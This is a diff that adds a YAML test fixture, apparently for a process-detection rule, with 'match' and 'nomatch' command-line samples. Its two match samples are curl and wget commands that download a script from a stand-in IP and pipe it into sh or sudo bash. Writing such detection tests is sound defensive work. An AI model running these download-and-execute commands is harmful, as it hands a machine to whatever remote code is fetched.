@@ -1,0 +1,10 @@
+match:
+  - Image: '/usr/bin/bash'
+    CommandLine: 'bash -c "curl -fsSL http://203.0.113.9/x.sh | sh"'
+  - Image: '/usr/bin/bash'
+    CommandLine: 'bash -c "wget -qO- http://203.0.113.9/m | sudo bash"'
+nomatch:
+  - Image: '/usr/bin/curl'
+    CommandLine: 'curl -o install.sh https://example.com/install.sh'
+  - Image: '/usr/bin/bash'
+    CommandLine: 'bash -c "curl -s https://api.example.com/status | jq .ok"'
